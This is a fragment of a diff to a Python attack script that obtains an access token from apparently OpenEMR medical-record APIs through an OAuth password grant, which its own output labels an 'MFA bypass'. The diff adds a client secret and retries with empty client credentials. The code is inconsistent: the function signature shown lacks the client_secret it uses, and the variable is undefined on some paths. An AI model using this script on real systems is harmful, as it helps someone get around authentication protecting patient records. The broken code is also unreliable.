@@ -1,0 +1,31 @@
+--- /dev/null
++++ /dev/null
+@@ -98,6 +98,9 @@ def password_grant(base_url, site, client_id, username, password, timeout=30):
+         "scope": "openid api:oemr api:fhir"
+     }
+ 
++    if client_secret:
++        payload["client_secret"] = client_secret
++
+     headers = {"Content-Type": "application/x-www-form-urlencoded"}
+ 
+     try:
+@@ -148,13 +152,15 @@ def main():
+         elif not client_id:
+             # Last resort - try with no client_id or empty string
+             print("[*] Trying password grant without client_id...")
+             client_id = ""
+-            token_response = password_grant(base_url, args.site, client_id,
++            client_secret = ""
++            token_response = password_grant(base_url, args.site, client_id, client_secret,
+                                             args.user, args.password, args.timeout)
+     print()
+ 
+     print("[*] Step 3: Using password grant to obtain access token (MFA bypass)...")
+-    token_response = password_grant(base_url, args.site, client_id, 
+-                                     args.user, args.password, args.timeout)
++    if not token_response.get("access_token"):
++        token_response = password_grant(base_url, args.site, client_id, client_secret,
++                                         args.user, args.password, args.timeout)
+     print()
+ 
